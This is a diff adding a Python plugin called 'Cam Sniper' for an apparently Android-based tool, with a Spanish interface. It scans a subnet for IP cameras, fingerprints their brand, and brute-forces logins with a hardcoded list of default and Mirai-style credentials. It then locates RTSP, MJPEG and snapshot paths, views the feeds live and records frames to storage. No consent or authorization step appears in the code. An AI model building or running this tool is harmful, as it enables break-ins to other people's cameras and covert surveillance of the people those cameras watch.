@@ -1,0 +1,554 @@
+__id__ = "cam_sniper"
+__name__ = "Cam Sniper"
+__version__ = "1.0.0"
+__author__ = "Ollie Bench"
+__description__ = "Cazador de cámaras de red: barrido, ONVIF, credenciales por defecto, preview en vivo y grabación de fotogramas"
+__icon__ = "rounded:videocam"
+__permissions__ = ["network", "files", "wifi"]
+
+import socket
+import threading
+import time
+import re
+import base64
+import json
+import random
+
+PORTS = [80, 8080, 554, 8554, 8000, 37777, 8899, 5000]
+
+CREDS = [
+    ("admin", "admin"), ("admin", ""), ("admin", "1234"), ("admin", "12345"),
+    ("admin", "123456"), ("admin", "1234567"), ("admin", "12345678"), ("admin", "123456789"),
+    ("admin", "password"), ("admin", "1111"), ("admin", "1111111"), ("admin", "666666"),
+    ("admin", "888888"), ("admin", "54321"), ("admin", "123"), ("admin", "4321"),
+    ("admin", "meinsm"), ("admin", "7ujMko0admin"), ("admin", "5up"), ("admin", "hi3518"),
+    ("admin", "juantech"), ("admin", "system"), ("admin", "ipcam"), ("admin", "pass"),
+    ("admin", "smcadmin"), ("admin", "telecomadmin"), ("admin", "vizxv"),
+    ("root", "root"), ("root", "pass"), ("root", "12345"), ("root", "123456"),
+    ("root", "888888"), ("root", "666666"), ("root", "vizxv"), ("root", "juantech"),
+    ("root", "icatch99"), ("root", "hkipc2016"), ("root", "jvc"), ("root", "anko"),
+    ("user", "user"), ("service", "service"), ("guest", "guest"), ("operator", "operator"),
+    ("888888", "888888"), ("666666", "666666"), ("1111", "1111"), ("default", "default"),
+    ("ubnt", "ubnt"), ("Admin", "123456"), ("admin", "1234567890"), ("admin", "qwerty"),
+]
+
+RTSP_PATHS = [
+    "/Streaming/Channels/101", "/Streaming/Channels/102", "/Streaming/Channels/1",
+    "/cam/realmonitor?channel=1&subtype=0", "/cam/realmonitor?channel=1&subtype=1",
+    "/h264/ch1/main/av_stream", "/h264/ch1/sub/av_stream", "/live/ch00_0",
+    "/media/video1", "/media/video2", "/11", "/12", "/1/h264major", "/profile5/media.smp",
+    "/ch0_0.264", "/ch01/0", "/unicast/c1/s0/live", "/mpeg4", "/video.h264",
+]
+
+MJPEG_PATHS = [
+    "/cgi-bin/mjpg/video.cgi", "/cgi-bin/mjpg/video.cgi?channel=1&subtype=0",
+    "/video.cgi", "/videostream.cgi", "/mjpg/video.mjpg", "/mjpg/video.cgi",
+    "/axis-cgi/mjpg/video.cgi", "/Streaming/channels/1/httpPreview",
+    "/Streaming/channels/2/httpPreview", "/webcam/mjpeg.cgi", "/nph-mjpeg.cgi",
+    "/cgi-bin/video.cgi", "/onvif-http/snapshot?Profile_1", "/cgi-bin/net_video.cgi",
+]
+
+SNAP_PATHS = [
+    "/snapshot.jpg", "/cgi-bin/snapshot.cgi", "/cgi-bin/snapshot.cgi?chn=0",
+    "/onvif/snapshot.jpg", "/tmpfs/auto.jpg", "/webcapture.jpg?command=snap&channel=1",
+    "/cgi-bin/images_cgi?channel=0&put=1", "/snapshot.cgi", "/image.jpg", "/img/snapshot.cgi",
+    "/axis-cgi/jpg/image.cgi", "/Streaming/channels/1/picture", "/cgi-bin/snapshot?0",
+]
+
+BRANDS = [
+    ("hikvision", "Hikvision", re.compile(r"hikvision|HIKVISION|DVRDVS-Webs|App-webs", re.I)),
+    ("dahua", "Dahua", re.compile(r"dahua|Dahua|WEB SERVICE", re.I)),
+    ("axis", "Axis", re.compile(r"axis|AXIS", re.I)),
+    ("foscam", "Foscam", re.compile(r"foscam|Foscam", re.I)),
+    ("reolink", "Reolink", re.compile(r"reolink|Reolink", re.I)),
+    ("tplink", "TP-Link", re.compile(r"tp-link|TP-LINK|Tapo", re.I)),
+    ("sony", "Sony", re.compile(r"sony|SNC-", re.I)),
+    ("bosch", "Bosch", re.compile(r"bosch|Bosch", re.I)),
+    ("vivotek", "Vivotek", re.compile(r"vivotek|Vivotek", re.I)),
+    ("ubiquiti", "Ubiquiti", re.compile(r"ubiquiti|airCam|UVC", re.I)),
+    ("xiaomi", "Xiaomi", re.compile(r"xiaomi|mijia|chuangmi", re.I)),
+    ("samsung", "Samsung", re.compile(r"samsung|Samsung Techwin|Hanwha", re.I)),
+]
+
+
+class CamSniper(BasePlugin):
+    def __init__(self):
+        super().__init__()
+        self.stop_event = threading.Event()
+        self.running = False
+        self.log_lines = []
+        self.cameras = []
+        self.view_thread = None
+        self.current_frame = None
+        self.frame_meta = ""
+        self.recording = False
+        self.rec_count = 0
+
+    def on_plugin_load(self):
+        self.add_module(
+            title="Cam Sniper",
+            description="Encuentra cámaras en la red, entra con credenciales por defecto y las ves en vivo",
+            icon="videocam",
+            screen="main",
+            section="OTHER",
+        )
+        saved = self.get_setting("cameras", None)
+        if saved:
+            try:
+                self.cameras = json.loads(saved)
+            except Exception:
+                pass
+
+    def on_plugin_unload(self):
+        self.stop_event.set()
+
+    def log(self, msg):
+        self.log_lines.append(time.strftime("%H:%M:%S") + "  " + str(msg))
+        self.log_lines = self.log_lines[-60:]
+        try:
+            self.refresh()
+        except Exception:
+            pass
+
+    def save_cams(self):
+        self.set_setting("cameras", json.dumps(self.cameras))
+
+    # ---------- red ----------
+    def subnet_default(self):
+        custom = str(self.get_setting("subnet", "") or "").strip()
+        if custom:
+            if "/" not in custom:
+                custom += "/24"
+            return custom
+        try:
+            info = json.loads(str(self.api.getAndroid().netInterfacesJson()))
+            for it in info:
+                ip = it.get("ip") or it.get("address")
+                if ip and not str(ip).startswith("127.") and ":" not in str(ip):
+                    return str(ip).rsplit(".", 1)[0] + ".0/24"
+        except Exception:
+            pass
+        return "192.168.1.0/24"
+
+    def ip_range(self, cidr):
+        base, bits = cidr.split("/")
+        bits = int(bits)
+        octets = [int(x) for x in base.split(".")]
+        start = (octets[0] << 24) | (octets[1] << 16) | (octets[2] << 8) | octets[3]
+        host_bits = 32 - bits
+        if host_bits > 16:
+            host_bits = 16
+        n = 1 << host_bits
+        for i in range(n):
+            v = start + i
+            yield "%d.%d.%d.%d" % ((v >> 24) & 255, (v >> 16) & 255, (v >> 8) & 255, v & 255)
+
+    # ---------- HTTP/RTSP a mano ----------
+    def http_get(self, ip, port, path, user=None, pw=None, timeout=4, limit=256 * 1024):
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        s.settimeout(timeout)
+        try:
+            s.connect((ip, port))
+            req = "GET %s HTTP/1.0\r\nHost: %s\r\nUser-Agent: Mozilla/5.0\r\nConnection: close\r\n" % (path, ip)
+            if user is not None:
+                token = base64.b64encode(("%s:%s" % (user, pw)).encode()).decode()
+                req += "Authorization: Basic %s\r\n" % token
+            req += "\r\n"
+            s.sendall(req.encode())
+            data = b""
+            while len(data) < limit:
+                chunk = s.recv(8192)
+                if not chunk:
+                    break
+                data += chunk
+            head, _, body = data.partition(b"\r\n\r\n")
+            status = 0
+            first = head.split(b"\r\n")[0].decode(errors="ignore")
+            m = re.match(r"HTTP/\S+\s+(\d+)", first)
+            if m:
+                status = int(m.group(1))
+            headers = {}
+            for line in head.split(b"\r\n")[1:]:
+                if b":" in line:
+                    k, v = line.split(b":", 1)
+                    headers[k.decode().strip().lower()] = v.decode(errors="ignore").strip()
+            return status, headers, body
+        except Exception:
+            return -1, {}, b""
+        finally:
+            try:
+                s.close()
+            except Exception:
+                pass
+
+    def rtsp_probe(self, ip, port, method, path, user=None, pw=None, timeout=4):
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        s.settimeout(timeout)
+        try:
+            s.connect((ip, port))
+            req = "%s %s RTSP/1.0\r\nCSeq: 1\r\nUser-Agent: DolphyCamSniper\r\n" % (method, path)
+            if user is not None:
+                token = base64.b64encode(("%s:%s" % (user, pw)).encode()).decode()
+                req += "Authorization: Basic %s\r\n" % token
+            req += "\r\n"
+            s.sendall(req.encode())
+            data = s.recv(4096)
+            status = 0
+            m = re.match(rb"RTSP/\S+\s+(\d+)", data)
+            if m:
+                status = int(m.group(1))
+            return status, data
+        except Exception:
+            return -1, b""
+        finally:
+            try:
+                s.close()
+            except Exception:
+                pass
+
+    def brand_of(self, headers, body):
+        blob = (headers.get("server", "") + " " + body[:4000].decode(errors="ignore"))
+        for key, label, rx in BRANDS:
+            if rx.search(blob):
+                return label
+        if "onvif" in blob.lower():
+            return "ONVIF genérico"
+        return "?"
+
+    # ---------- ataque a una IP ----------
+    def attack_host(self, ip):
+        cam = {"ip": ip, "ports": [], "brand": "?", "creds": None, "stream": None, "snap": None, "onvif": None}
+        for port in PORTS:
+            if self.stop_event.is_set():
+                return None
+            st, headers, body = self.http_get(ip, port, "/", timeout=2)
+            if st > 0:
+                cam["ports"].append(port)
+                if st == 401 or st == 403:
+                    cam["auth"] = True
+                b = self.brand_of(headers, body)
+                if b != "?":
+                    cam["brand"] = b
+                break
+        if not cam["ports"]:
+            st, _ = self.rtsp_probe(ip, 554, "OPTIONS", "rtsp://%s:554/" % ip, timeout=2)
+            if st > 0:
+                cam["ports"].append(554)
+                cam["brand"] = "RTSP genérico"
+            else:
+                st, _ = self.rtsp_probe(ip, 8554, "OPTIONS", "rtsp://%s:8554/" % ip, timeout=2)
+                if st > 0:
+                    cam["ports"].append(8554)
+                    cam["brand"] = "RTSP genérico"
+        if not cam["ports"]:
+            return None
+        # credenciales por defecto
+        creds = None
+        http_port = next((p for p in cam["ports"] if p in (80, 8080, 8000, 8899, 5000)), None)
+        rtsp_port = next((p for p in cam["ports"] if p in (554, 8554)), None)
+        for user, pw in CREDS:
+            if self.stop_event.is_set():
+                return None
+            ok = False
+            if http_port:
+                st, headers, body = self.http_get(ip, http_port, "/", user, pw, timeout=3)
+                if st == 200:
+                    ok = True
+            if not ok and rtsp_port:
+                st, _ = self.rtsp_probe(ip, rtsp_port, "DESCRIBE", "rtsp://%s:%d/Streaming/Channels/101" % (ip, rtsp_port), user, pw, timeout=3)
+                if st == 200:
+                    ok = True
+            if ok:
+                creds = (user, pw)
+                break
+        cam["creds"] = creds
+        # onvif
+        if http_port:
+            onvif = self.onvif_info(ip, http_port, creds)
+            if onvif:
+                cam["onvif"] = onvif
+                if onvif.get("model") and cam["brand"] in ("?", "ONVIF genérico"):
+                    cam["brand"] = onvif["model"]
+                if onvif.get("uri"):
+                    cam["stream"] = onvif["uri"]
+        # rutas de stream
+        if cam["stream"] is None and rtsp_port and creds:
+            u, p = creds
+            for path in RTSP_PATHS:
+                if self.stop_event.is_set():
+                    return None
+                st, _ = self.rtsp_probe(ip, rtsp_port, "DESCRIBE", "rtsp://%s:%d%s" % (ip, rtsp_port, path), u, p, timeout=3)
+                if st == 200:
+                    cam["stream"] = "rtsp://%s:%s@%s:%d%s" % (u, p, ip, rtsp_port, path)
+                    break
+        # rutas de snapshot/mjpeg
+        if http_port and creds:
+            u, p = creds
+            for path in SNAP_PATHS:
+                st, headers, body = self.http_get(ip, http_port, path, u, p, timeout=3, limit=1_500_000)
+                if st == 200 and len(body) > 500 and body[:2] == b"\xff\xd8":
+                    cam["snap"] = {"port": http_port, "path": path, "user": u, "pw": p}
+                    break
+            if cam["snap"] is None:
+                for path in MJPEG_PATHS:
+                    st, headers, body = self.http_get(ip, http_port, path, u, p, timeout=3, limit=300_000)
+                    if st == 200 and b"multipart/x-mixed-replace" in str(headers).lower().encode():
+                        cam["snap"] = {"port": http_port, "path": path, "user": u, "pw": p, "mjpeg": True}
+                        break
+        return cam
+
+    def onvif_info(self, ip, port, creds):
+        try:
+            soap = (
+                '<?xml version="1.0" encoding="utf-8"?>'
+                '<s:Envelope xmlns:s="http://www.w3.org/2003/05/soap-envelope">'
+                '<s:Body><GetDeviceInformation xmlns="http://www.onvif.org/ver10/device/wsdl"/>'
+                '</s:Body></s:Envelope>'
+            )
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(4)
+            s.connect((ip, port))
+            req = (
+                "POST /onvif/device_service HTTP/1.1\r\nHost: %s\r\n"
+                "Content-Type: application/soap+xml; charset=utf-8\r\n"
+                "Content-Length: %d\r\nConnection: close\r\n" % (ip, len(soap))
+            )
+            if creds:
+                token = base64.b64encode(("%s:%s" % creds).encode()).decode()
+                req += "Authorization: Basic %s\r\n" % token
+            req += "\r\n"
+            s.sendall(req.encode() + soap.encode())
+            data = b""
+            while len(data) < 500_000:
+                chunk = s.recv(8192)
+                if not chunk:
+                    break
+                data += chunk
+            s.close()
+            text = data.decode(errors="ignore")
+            if "GetDeviceInformationResponse" not in text:
+                return None
+            info = {}
+            for tag in ("Manufacturer", "Model", "FirmwareVersion"):
+                m = re.search(r"<[^>]*:%s>([^<]*)</[^>]*:%s>" % (tag, tag), text)
+                if m:
+                    info[tag.lower()] = m.group(1).strip()
+            if not info:
+                return None
+            return info
+        except Exception:
+            return None
+
+    # ---------- barrido ----------
+    def start_scan(self):
+        if self.running:
+            self.stop_event.set()
+            self.running = False
+            self.log("Escaneo detenido")
+            return
+        self.stop_event.clear()
+        self.running = True
+        cidr = self.subnet_default()
+        self.log("Escaneando %s ..." % cidr)
+        t = threading.Thread(target=self.scan_worker, args=(cidr,), daemon=True)
+        t.start()
+
+    def scan_worker(self, cidr):
+        lock = threading.Lock()
+        found = []
+
+        def work(ip):
+            if self.stop_event.is_set():
+                return
+            try:
+                cam = self.attack_host(ip)
+                if cam:
+                    with lock:
+                        found.append(cam)
+                        self.cameras = [c for c in self.cameras if c["ip"] != cam["ip"]] + [cam]
+                    self.log("CÁMARA %s (%s) — creds: %s" % (
+                        ip, cam["brand"], ("%s/%s" % cam["creds"]) if cam["creds"] else "ninguna"))
+                    self.save_cams()
+            except Exception as e:
+                self.log("Error %s: %s" % (ip, e))
+
+        threads = []
+        for ip in self.ip_range(cidr):
+            if self.stop_event.is_set():
+                break
+            t = threading.Thread(target=work, args=(ip,), daemon=True)
+            t.start()
+            threads.append(t)
+            while sum(1 for x in threads if x.is_alive()) >= 40:
+                time.sleep(0.1)
+        for t in threads:
+            t.join()
+        self.running = False
+        self.log("Escaneo terminado: %d cámaras" % len(found))
+
+    # ---------- visor ----------
+    def open_viewer(self, ip):
+        self.set_setting("view_ip", ip)
+        self.stop_viewer()
+        self.navigate("view")
+
+    def stop_viewer(self):
+        self.stop_view_event = threading.Event() if not hasattr(self, "stop_view_event") else self.stop_view_event
+        try:
+            self.stop_view_event.set()
+        except Exception:
+            pass
+
+    def viewer_loop(self, ip):
+        self.stop_view_event = threading.Event()
+        self.current_frame = None
+        cam = next((c for c in self.cameras if c["ip"] == ip), None)
+        if not cam:
+            return
+        snap = cam.get("snap") or {}
+        mode = str(self.get_setting("view_mode", "snapshot") or "snapshot")
+        while not self.stop_view_event.is_set():
+            try:
+                if snap.get("mjpeg") and mode == "mjpeg":
+                    frame = self.fetch_mjpeg_frame(snap)
+                else:
+                    if not snap:
+                        self.frame_meta = "Sin snapshot — usa una cámara con credenciales"
+                        time.sleep(1)
+                        continue
+                    frame = self.fetch_snapshot(snap)
+                if frame:
+                    self.current_frame = base64.b64encode(frame).decode()
+                    self.frame_meta = "%d KB  %s" % (len(frame) // 1024, time.strftime("%H:%M:%S"))
+                    if self.recording:
+                        self.save_frame(frame)
+                    try:
+                        self.refresh()
+                    except Exception:
+                        pass
+            except Exception as e:
+                self.frame_meta = "error: %s" % e
+            time.sleep(max(0.2, float(self.get_setting("view_delay", 0.8))))
+
+    def fetch_snapshot(self, snap):
+        st, headers, body = self.http_get(
+            str(self.get_setting("view_ip") or ""),
+            snap["port"], snap["path"], snap.get("user"), snap.get("pw"),
+            timeout=6, limit=2_000_000)
+        if st == 200 and body[:2] == b"\xff\xd8":
+            return body
+        return None
+
+    def fetch_mjpeg_frame(self, snap):
+        # conexión persistente: busca el primer frame jpeg del stream multipart
+        try:
+            import struct
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(6)
+            s.connect((self.get_setting("view_ip"), snap["port"]))
+            req = "GET %s HTTP/1.1\r\nHost: %s\r\nUser-Agent: Mozilla/5.0\r\nConnection: close\r\n" % (snap["path"], self.get_setting("view_ip"))
+            if snap.get("user") is not None:
+                token = base64.b64encode(("%s:%s" % (snap["user"], snap["pw"])).encode()).decode()
+                req += "Authorization: Basic %s\r\n" % token
+            req += "\r\n"
+            s.sendall(req.encode())
+            buf = b""
+            while len(buf) < 400_000:
+                chunk = s.recv(8192)
+                if not chunk:
+                    break
+                buf += chunk
+                # primer frame jpeg completo
+                start = buf.find(b"\xff\xd8")
+                if start >= 0:
+                    end = buf.find(b"\xff\xd9", start)
+                    if end >= 0:
+                        s.close()
+                        return buf[start:end + 2]
+            s.close()
+            return None
+        except Exception:
+            return None
+
+    def save_frame(self, frame):
+        try:
+            name = "grabs/cam_%s_%d.jpg" % (str(self.get_setting("view_ip", "x")).replace(".", "_"), int(time.time() * 1000))
+            self.api.getAndroid().filesWriteBase64(name, base64.b64encode(frame).decode())
+            self.rec_count += 1
+        except Exception:
+            pass
+
+    def toggle_record(self, v):
+        self.recording = bool(v)
+        if self.recording:
+            self.log("Grabación activada (frames a la carpeta del plugin)")
+
+    # ---------- UI ----------
+    def screen_main(self, ui, api, state):
+        rows = []
+        for cam in self.cameras[-40:]:
+            rows.append(ui.function_row(
+                title="%s — %s" % (cam["ip"], cam.get("brand", "?")),
+                description="creds: %s  |  stream: %s  |  snap: %s" % (
+                    ("%s/%s" % cam["creds"]) if cam.get("creds") else "no",
+                    "sí" if cam.get("stream") else "no",
+                    "sí" if cam.get("snap") else "no",
+                ),
+                icon="videocam",
+                on_click=(lambda ip: (lambda: self.open_viewer(ip)))(cam["ip"]),
+            ))
+        return ui.scaffold(
+            title="Cam Sniper",
+            content=ui.column([
+                ui.card([
+                    ui.text("Cazador de cámaras", "titleMedium"),
+                    ui.text(
+                        "Barre la red, detecta cámaras por HTTP/RTSP/ONVIF, prueba credenciales "
+                        "por defecto y abre el stream. Todo dentro de la red donde estés conectado.",
+                        "bodySmall",
+                    ),
+                ]),
+                ui.card([
+                    ui.text_field(value=self.subnet_default(),
+                                  on_change=lambda v: self.set_setting("subnet", v.strip()),
+                                  label="Subred (CIDR)"),
+                    ui.button("Escaneo completo" if not self.running else "DETENER",
+                              self.start_scan, style="filled" if not self.running else "tonal"),
+                    ui.text("%d cámaras en la lista" % len(self.cameras), "bodySmall"),
+                ]),
+                ui.card([ui.text("Cámaras encontradas", "titleMedium")] + (rows or [ui.text("Nada todavía — pulsa escanear", "bodySmall")])),
+                ui.card([ui.log_panel("\n".join(self.log_lines[-16:]), max_height=140)]),
+            ], padding=16, spacing=12),
+        )
+
+    def screen_view(self, ui, api, state):
+        ip = str(self.get_setting("view_ip", "") or "")
+        if not self.view_thread or not self.view_thread.is_alive():
+            self.view_thread = threading.Thread(target=self.viewer_loop, args=(ip,), daemon=True)
+            self.view_thread.start()
+        img = ui.image(
+            source=("data:image/jpeg;base64," + self.current_frame) if self.current_frame else "",
+            fill_max_width=True,
+            corner_radius=12,
+        )
+        return ui.scaffold(
+            title="Visor — %s" % ip,
+            show_back=True,
+            content=ui.column([
+                ui.card([img, ui.text(self.frame_meta or "esperando frame...", "bodySmall")]),
+                ui.card([
+                    ui.button_group(
+                        options=["snapshot", "mjpeg"],
+                        selected=self.get_setting("view_mode", "snapshot") or "snapshot",
+                        on_select=lambda v: self.set_setting("view_mode", v),
+                    ),
+                    ui.slider(value=float(self.get_setting("view_delay", 0.8)),
+                              on_change=lambda v: self.set_setting("view_delay", float(v)),
+                              minimum=0.2, maximum=5.0,
+                              title="Intervalo entre frames (s)"),
+                    ui.switch(checked=self.recording, on_change=self.toggle_record,
+                              title="Grabar fotogramas (%d guardados)" % self.rec_count),
+                    ui.button("Volver al escáner", lambda: self.navigate("main"), style="tonal"),
+                ]),
+            ], padding=16, spacing=12),
+        )
